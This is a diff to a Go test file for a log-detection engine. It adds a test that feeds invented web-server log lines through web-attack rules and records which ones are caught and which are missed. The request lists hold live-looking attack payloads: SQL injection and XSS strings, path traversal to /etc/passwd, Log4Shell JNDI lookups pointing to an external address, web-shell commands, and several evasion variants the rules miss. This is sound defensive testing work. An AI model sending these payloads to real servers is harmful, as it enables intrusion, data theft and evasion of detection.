@@ -5,6 +5,7 @@ package detect
 import (
 	"context"
 	"database/sql"
+	"encoding/json/v2"
 	"fmt"
 	"log/slog"
 	"math/rand/v2"
@@ -544,8 +545,8 @@ func starterRules(t *testing.T) (sources []string) {
 func starterFiles(t *testing.T) []string {
 	t.Helper()
 	files, err := filepath.Glob("../../rules/*/*.yml")
-	if err != nil || len(files) != 75 {
-		t.Fatalf("found %d starter rules, want 75: %v", len(files), err)
+	if err != nil || len(files) != 94 {
+		t.Fatalf("found %d starter rules, want 94: %v", len(files), err)
 	}
 	return files
 }
@@ -590,6 +591,86 @@ func TestStarterRules(t *testing.T) {
 				t.Errorf("other sample: %+v", matches)
 			}
 		})
+	}
+}
+
+// Requests that somebody invented, as a web server would log them. The rules for single
+// requests have to find these attacks, whatever web server it is, and nothing in the
+// harmless ones. What they miss is here too, so that a change shows.
+func TestWebRequests(t *testing.T) {
+	t.Parallel()
+	cfg := newEnv(t).cfg.ClickHouse
+	found := []string{
+		"/p?id=1%20UNION%20SELECT%201,2", "/p?id=1%20%55NION%20%53ELECT%201,2", "/p?id=1%20UNION/*x*/SELECT%201,2", "/p?id=1%20UNION%0ASELECT%201,2",
+		"/p?id=1%2520UNION%2520SELECT%25201,2", "/p/1%20UNION%20SELECT%201,2", "/p?id=1%27%20OR%20%271%27=%271", "/p?id=1%27+AND+SLEEP(5)--+", "/p?id=1+AND+1=1",
+		"/p?q=%3Cscript%3Ealert(1)%3C/script%3E", "/p?q=%253Cscript%253Ealert(1)%253C/script%253E", "/p?q=%3Cimg%20src=x%20onerror=alert(1)%3E",
+		"/x?f=..%2f..%2f..%2fetc%2fpasswd", "/x?f=%252e%252e%252f%252e%252e%252fetc%252fpasswd", "/cgi-bin/.%2e/.%2e/.%2e/bin/sh",
+		"/x?n=%7B%7B7*7%7D%7D", "/x?n=%24%7Bjndi%3Aldap%3A%2F%2F203.0.113.7%2Fa%7D", "/x?n=%24%7B%24%7Blower%3Aj%7Dndi%3Aldap%3A%2F%2Fx%7D",
+		"/up/shell.php?cmd=whoami", "/up/shell.php?cmd=cat%20/etc/passwd", "/.git/config",
+	}
+	missed := []string{
+		"/p?id=(SELECT+password+FROM+users)", "/p?id=1+OR+2>1", "/x?f=....//....//app.ini", "/up/shell.php?cmd=ls", "/up/shell.php?c=d2hvYW1p",
+	}
+	harmless := []string{
+		"/search?q=credit+union+selection", "/search?q=select+a+union+rep", "/docs/sql/select", "/blog/how-to-script-in-bash", "/p?redirect=%2Fhome%2Falice",
+		"/a?b=1%2B1%3D2", "/img/..%20dots.png", "/forum?text=I%20like%20%3C3%20scripts", "/api?filter=name%20or%20id", "/q?s=O%27Brien",
+		"/?utm_campaign=%7B%7Bcampaign.name%7D%7D", "/shop/repo.git/info/refs", "/list?order=price&sort=id",
+	}
+	files, err := filepath.Glob("../../rules/sigma*/web_*.yml")
+	if err != nil || len(files) < 15 {
+		t.Fatal(files, err)
+	}
+	var rules []Rule
+	for _, path := range files {
+		source, err := os.ReadFile(path)
+		if err != nil {
+			t.Fatal(err)
+		}
+		rule, err := Parse(source)
+		if err != nil {
+			t.Fatal(err)
+		}
+		rules = append(rules, rule)
+	}
+	requests := slices.Concat(found, missed, harmless)
+	for source, line := range map[string]string{
+		"nginx.access":  `203.0.113.9 - - [01/Jan/2027:10:00:00 +0000] "GET %s HTTP/1.1" 200 512 "-" "x"`,
+		"apache.access": `shop.example:443 203.0.113.9 - - [01/Jan/2027:10:00:00 +0000] "GET %s HTTP/1.1" 200 512 "-" "x"`,
+		"caddy.access":  `{"ts":1798797600,"logger":"http.log.access","request":{"remote_ip":"203.0.113.9","method":"GET","uri":"%s"},"status":200}`,
+	} {
+		var sample strings.Builder
+		for _, request := range requests {
+			raw, err := json.Marshal(fmt.Sprintf(line, request))
+			if err != nil {
+				t.Fatal(err)
+			}
+			fmt.Fprintf(&sample, `{"source_type": %q, "host.name": "h", "raw": %s}`+"\n", source, raw)
+		}
+		events, err := ReadSample(strings.NewReader(sample.String()))
+		if err != nil {
+			t.Fatal(err)
+		}
+		by := map[string][]string{} // titles of the rules by request
+		for _, rule := range rules {
+			matches, err := Test(t.Context(), cfg, rule, events)
+			if err != nil {
+				t.Fatal(err)
+			}
+			for _, m := range matches {
+				for _, e := range m.Evidence {
+					var n int
+					if _, err := fmt.Sscanf(e.EventID, "line-%d", &n); err != nil {
+						t.Fatal(err)
+					}
+					by[requests[n-1]] = append(by[requests[n-1]], rule.Title)
+				}
+			}
+		}
+		for i, request := range requests {
+			if rules, want := by[request], i < len(found); (rules != nil) != want {
+				t.Errorf("%s: %s found by %q, want found = %v", source, request, rules, want)
+			}
+		}
 	}
 }
 
